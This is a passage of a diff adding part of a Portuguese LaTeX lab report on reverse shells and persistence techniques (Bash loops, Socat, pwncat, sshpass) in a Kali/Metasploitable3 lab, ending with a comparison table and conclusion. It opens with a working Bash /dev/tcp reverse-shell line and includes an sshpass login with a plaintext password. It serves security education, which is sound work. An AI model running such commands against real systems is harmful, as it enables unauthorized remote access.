+/bin/bash -i >& /dev/tcp/192.168.24.6/6666 0>&1
+\end{verbatim}
+
+\subsubsection{Recursos Observados}
+
+Durante os testes, o pwncat demonstrou suporte a:
+
+\begin{itemize}
+    \item gerenciamento automatizado de sessões;
+    \item estabilização de TTY;
+    \item recuperação facilitada da conexão;
+    \item inspeção detalhada da sessão comprometida.
+\end{itemize}
+
+Embora não tenha sido implementada persistência avançada no sistema operacional alvo, a ferramenta demonstrou capacidade de facilitar manutenção operacional do acesso remoto.
+
+\subsection{Atividade Complementar com sshpass}
+
+\subsubsection{Descrição}
+
+Como atividade complementar controlada, foi utilizado o \texttt{sshpass} para automatizar autenticação SSH em ambiente restritivo de laboratório.
+
+O objetivo foi simular cenários nos quais credenciais válidas estejam disponíveis para automação controlada de conexões remotas, sem expansão lateral ou aumento indevido de privilégios.
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+sshpass -p "vagrant" ssh vagrant@192.168.24.7
+\end{verbatim}
+
+\subsubsection{Funcionamento Observado}
+
+A autenticação automática foi realizada corretamente, permitindo acesso remoto ao sistema alvo sem necessidade de interação manual para inserção da senha.
+
+\subsubsection{Análise Técnica}
+
+\begin{itemize}
+    \item útil em automações controladas;
+    \item reduz interação manual;
+    \item não recomendado em ambientes produtivos devido à exposição de credenciais em linha de comando.
+\end{itemize}
+
+\subsection{Tabela Comparativa dos Mecanismos de Persistência}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.4}
+\begin{tabular}{|p{3cm}|p{3cm}|p{3cm}|p{5cm}|}
+\hline
+\textbf{Mecanismo} & \textbf{Persistência} & \textbf{Estabilidade} & \textbf{Limitações Observadas} \\
+\hline
+Loop Bash & Média & Média & Pouca robustez contra falhas prolongadas \\
+\hline
+Socat Persistente & Alta & Alta & Dependência da ferramenta Socat \\
+\hline
+pwncat & Alta & Alta & Necessidade de configuração adicional \\
+\hline
+sshpass & Baixa & Alta & Exposição de credenciais em texto simples \\
+\hline
+\end{tabular}
+\caption{Comparação dos mecanismos de persistência implementados}
+\end{table}
+
+\subsection{Itens de Verificação}
+
+Ao término da etapa, foi possível validar:
+
+\begin{itemize}
+    \item reconexão automática de shells reversos;
+    \item persistência básica em sessões TCP;
+    \item estabilidade das conexões persistentes;
+    \item automação controlada de autenticação remota;
+    \item documentação técnica adequada dos mecanismos utilizados.
+\end{itemize}
+
+\subsection{Justificativa Técnica das Escolhas}
+
+As abordagens selecionadas permitiram avaliar diferentes níveis de persistência e automação operacional em ambientes de segurança ofensiva.
+
+O uso de loops Bash apresentou simplicidade e rápida implementação, sendo adequado para cenários básicos de laboratório. O Socat demonstrou maior robustez e estabilidade, tornando-se mais apropriado para sessões persistentes.
+
+O pwncat forneceu funcionalidades adicionais voltadas ao gerenciamento operacional da sessão comprometida, enquanto o sshpass permitiu simular automação de acesso em cenários restritivos controlados.
+
+Todas as atividades foram realizadas exclusivamente em ambiente isolado de laboratório, sem qualquer interação com sistemas externos.
+
+\section*{Conclusão}
+
+O desenvolvimento deste trabalho permitiu aplicar, de forma prática e controlada, diversos conceitos fundamentais relacionados à segurança ofensiva e acesso remoto em sistemas Linux. A utilização do ambiente composto por Kali Linux e Metasploitable3 possibilitou a implementação de diferentes tipos de shells reversos, permitindo comparar níveis de complexidade, estabilidade, interatividade e persistência operacional.
+
+Os testes realizados demonstraram que shells reversos simples oferecem rápida implementação e baixo nível de complexidade, enquanto soluções mais avançadas, como Meterpreter, Socat e pwncat, fornecem recursos adicionais de pós-exploração, melhor gerenciamento de sessões e maior estabilidade operacional.
+
+Também foi possível validar mecanismos básicos de persistência e automação de reconexão, evidenciando a importância dessas técnicas em cenários ofensivos e demonstrando como interrupções simples de conexão podem ser contornadas através de scripts e ferramentas específicas.Além do aprendizado técnico relacionado às ferramentas utilizadas, o trabalho contribuiu para a compreensão prática das técnicas empregadas em operações ofensivas modernas, reforçando a importância do conhecimento defensivo para identificação, monitoramento e mitigação de ameaças cibernéticas.
+
+Todas as atividades foram realizadas exclusivamente em ambiente isolado e controlado, respeitando princípios éticos e boas práticas de segurança da informação. Dessa forma, o trabalho consolidou conhecimentos importantes relacionados à segurança ofensiva, pós-exploração, persistência e gerenciamento de conexões remotas em ambientes Linux.
+
+
+\end{document}
